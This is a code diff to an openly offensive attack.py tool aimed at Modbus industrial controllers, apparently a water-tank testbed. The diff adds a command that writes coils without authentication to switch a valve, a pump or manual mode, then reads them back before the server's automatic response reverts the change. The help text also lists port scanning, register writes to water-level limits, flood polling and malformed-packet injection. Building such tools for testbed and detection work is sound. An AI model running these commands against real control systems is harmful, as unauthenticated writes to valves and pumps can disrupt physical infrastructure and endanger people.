@@ -5,6 +5,7 @@
   attack.py scan HOST [PORTS]              nmap 으로 포트 스캔 (기본 20-120,443,502,1883,8000)
   attack.py read HOST                      Modbus 읽기 (수위 · 모터 · 상태 비트 · 코일 · 설정값)
   attack.py write-coil HOST ADDR 0|1       무인증 코일 쓰기 (FC05)   코일 0 밸브 · 1 펌프 · 2 수동 모드
+  attack.py write-coil-read HOST ADDR 0|1  쓰고 같은 연결로 바로 코일을 읽는다 (서버 자동 대응이 되돌리기 전의 상태 - 사이드카 SC6)
   attack.py write-reg HOST ADDR VALUE      무인증 홀딩 레지스터 쓰기 (FC06)   0 수위 상한 · 1 수위 하한
   attack.py poll HOST N                    입력 레지스터를 N 번 빠르게 읽는다 (비정상 폴링 · 정찰 감시 흉내)
   attack.py inject HOST                    형식이 잘못된 Modbus 요청 3개 (프로토콜 번호 · MBAP 길이 · 표준 밖 함수 코드 90) - 명령 주입 흉내
@@ -65,6 +66,11 @@ def main():
     elif cmd == "write-coil":
         r = modbus(a[0]).write_coil(int(a[1]), bool(int(a[2])), slave=1)
         out(ok=not r.isError(), response=str(r)[:80])
+    elif cmd == "write-coil-read":
+        c = modbus(a[0])
+        r = c.write_coil(int(a[1]), bool(int(a[2])), slave=1)
+        co = c.read_coils(0, 3, slave=1)
+        out(ok=not r.isError(), response=str(r)[:80], coils=None if co.isError() else list(co.bits[:3]))
     elif cmd == "write-reg":
         r = modbus(a[0]).write_register(int(a[1]), int(a[2]), slave=1)
         out(ok=not r.isError(), response=str(r)[:80])
